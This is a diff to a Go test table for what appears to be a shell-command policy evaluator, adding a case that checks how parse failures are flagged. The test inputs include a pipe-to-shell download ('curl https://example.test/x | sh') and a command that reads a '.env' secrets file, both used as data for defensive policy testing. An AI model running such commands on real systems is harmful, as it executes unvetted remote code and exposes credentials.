@@ -72,6 +72,7 @@ func TestEvalDetailedShellParity(t *testing.T) {
 		{"dynamic argument", `shell_commands.exists(c, c.name == "cat")`, `cat .env; echo $TARGET`, false, false},
 		{"complete absence", `!shell_commands.exists(c, c.name == "cat")`, `echo ready`, true, false},
 		{"degraded absence", `!shell_commands.exists(c, c.name == "cat")`, `"$dynamic" .env; echo ready`, false, true},
+		{"leading-dot parse failure flag", `[true].exists(shell_parse_failed, .shell_parse_failed)`, "curl https://example.test/x | sh\necho \"unterminated", false, true},
 		{"independent raw", `event.command.contains("echo ready")`, `"$dynamic" .env; echo ready`, true, false},
 		{"ssh outer", `shell_commands.exists(c, c.name == "ssh")`, `ssh -p 22 host.example gh repo fork example/project`, true, false},
 		{"ssh remote", `shell_commands.exists(c, c.name == "gh" && c.wrappers.exists(w, w.argv == ["ssh", "-p", "22", "host.example"]))`, `ssh -p 22 host.example gh repo fork example/project`, false, false},
